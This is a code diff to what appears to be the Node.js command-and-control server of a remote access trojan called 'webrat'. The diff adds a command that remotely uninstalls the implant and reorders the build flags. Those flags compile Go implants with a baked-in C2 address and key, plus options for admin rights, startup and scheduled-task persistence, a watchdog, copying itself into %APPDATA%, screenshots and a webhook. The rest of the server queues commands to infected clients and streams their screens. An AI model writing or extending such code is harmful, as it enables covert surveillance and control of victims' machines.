@@ -488,6 +488,13 @@ const server = http.createServer(async (req, res) => {
       return json(res, 200, { ok: true, stream: c.stream });
     }
 
+    if (action === 'uninstall' && req.method === 'POST') {
+      const cid = queue(c.id, 'uninstall', '');
+      const out = await waitOut(c, cid, 30000);
+      setTimeout(() => CLIENTS.delete(c.id), 1500);
+      return json(res, 200, out);
+    }
+
     if (action === 'mjpeg' && req.method === 'GET') {
       c.stream = true;
       res.writeHead(200, {
@@ -660,15 +667,13 @@ const server = http.createServer(async (req, res) => {
     const admin = b.admin ? '1' : '0';
     const startup = b.startup ? '1' : '0';
     const run = b.run ? '1' : '0';
-
-    const copy = b.copy ? '1' : '0';
-    const copyDir = String(b.copydir || '%APPDATA%').replace(/[^\w%\\.:/-]+/g, '').slice(0, 120) || '%APPDATA%';
-    const copyName = safeName(b.copyname) || 'webrat.exe';
-
     const schtask = b.schtask ? '1' : '0';
     const taskName = safeName(b.taskname) || 'webrat';
     const wd = b.wd ? '1' : '0';
     const wdName = safeName(b.wdname) || 'webrat_wd';
+    const copy = b.copy ? '1' : '0';
+    const copyDir = String(b.copydir || '%APPDATA%').replace(/[^\w%\\.:/-]+/g, '').slice(0, 120) || '%APPDATA%';
+    const copyName = safeName(b.copyname) || 'webrat.exe';
 
     let icon = null;
     const iconB64 = String(b.icon || '');
@@ -700,10 +705,10 @@ const server = http.createServer(async (req, res) => {
         `-X main.c2=${c2}`, `-X main.key=${KEY}`, `-X main.owner=${user.id}`,
         `-X main.tag=${tag}`, `-X main.build=${name}`,
         `-X main.admin=${admin}`, `-X main.startup=${startup}`, `-X main.run=${run}`,
-        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`,
-        `-X main.copy=${copy}`, `-X main.copyDir=${copyDir}`, `-X main.copyName=${copyName}`,
         `-X main.schtask=${schtask}`, `-X main.taskName=${taskName}`,
-        `-X main.wd=${wd}`, `-X main.wdName=${wdName}`
+        `-X main.wd=${wd}`, `-X main.wdName=${wdName}`,
+        `-X main.copyOn=${copy}`, `-X main.copyDir=${copyDir}`, `-X main.copyName=${copyName}`,
+        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`
       ];
       if (webhook) flags.push(`-X main.webhook=${webhook}`);
 
